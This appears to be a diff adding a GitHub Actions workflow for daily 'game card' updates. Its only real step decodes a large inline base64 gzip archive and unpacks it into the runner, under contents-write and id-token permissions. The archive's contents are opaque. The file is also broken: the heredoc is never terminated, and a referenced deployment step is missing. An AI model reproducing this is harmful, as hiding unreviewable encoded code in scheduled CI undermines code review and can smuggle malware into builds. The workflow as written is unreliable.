@@ -1,0 +1,44 @@
+name: 每日更新游戏卡片
+
+on:
+  schedule:
+    - cron: "0 23 * * *"
+  workflow_dispatch:
+
+permissions:
+  contents: write
+  pages: write
+  id-token: write
+
+concurrency:
+  group: github-pages
+  cancel-in-progress: false
+
+jobs:
+  update:
+    runs-on: ubuntu-latest
+    environment:
+      name: github-pages
+      url: ${{ steps.deployment.outputs.page_url }}
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+
+      - name: 展开项目源码
+        run: |
+          base64 -d <<'B64' | tar -xzf -
+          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
+          ikT6QF0IJggh+Q8sSDxo3y7vTbo4
